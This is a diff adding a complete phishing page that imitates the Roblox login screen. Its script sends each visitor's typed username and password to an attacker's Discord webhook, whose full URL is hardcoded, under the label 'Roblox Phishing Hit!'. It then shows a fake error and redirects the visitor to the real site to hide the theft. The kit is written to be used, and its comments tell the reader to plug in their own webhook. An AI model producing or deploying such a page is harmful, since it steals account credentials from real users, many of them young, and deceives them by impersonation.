@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox</title>
+    <style>
+        body { margin:0; padding:0; background:#0e0e0e; font-family:'Helvetica Neue', Arial, sans-serif; color:white; display:flex; align-items:center; justify-content:center; height:100vh; }
+        .container { width: 380px; background:#111; border-radius:8px; padding:40px 30px; box-shadow:0 0 20px rgba(0,0,0,0.8); }
+        .logo { text-align:center; margin-bottom:30px; }
+        .logo img { width:150px; }
+        input { width:100%; padding:12px; margin:10px 0; background:#222; border:none; border-radius:4px; color:white; font-size:16px; }
+        input:focus { outline:none; box-shadow:0 0 0 2px #00b3ff; }
+        button { width:100%; padding:12px; background:#00b3ff; border:none; border-radius:4px; color:white; font-size:18px; font-weight:bold; cursor:pointer; margin-top:10px; }
+        button:hover { background:#0099cc; }
+        .footer { text-align:center; margin-top:20px; font-size:12px; color:#666; }
+        .error { color:#ff6666; text-align:center; margin:10px 0; display:none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://www.roblox.com/favicon.ico" alt="Roblox"> <!-- Replace with real Roblox logo URL if needed -->
+            <h1 style="margin:10px 0 0 0; font-size:28px;">Log in to Roblox</h1>
+        </div>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="Username or Email" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <div class="error" id="errorMsg">Incorrect username or password. Please try again.</div>
+            <button type="submit">Log In</button>
+        </form>
+        <div class="footer">
+            <p>Forgot Password? | Sign up</p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // Send to your Discord webhook (replace with your own)
+            const webhook = "https://discord.com/api/webhooks/1517178586187174039/IOiCxVshItPDhrJHp7_zsNzXECuP8Y3mdq4cleiN2ZLFOBWP5zRBFTK9hEQuOyjU1IZl";
+            
+            fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `**Roblox Phishing Hit!**\n**Username:** ${username}\n**Password:** ${password}\n**IP:** ${window.location.hostname} - Time: ${new Date().toLocaleString()}`
+                })
+            }).then(() => {
+                // Fake success -> redirect to real Roblox
+                document.getElementById('errorMsg').style.display = 'block';
+                setTimeout(() => {
+                    window.location.href = "https://www.roblox.com/home";
+                }, 1500);
+            });
+        });
+    </script>
+</body>
+</html>
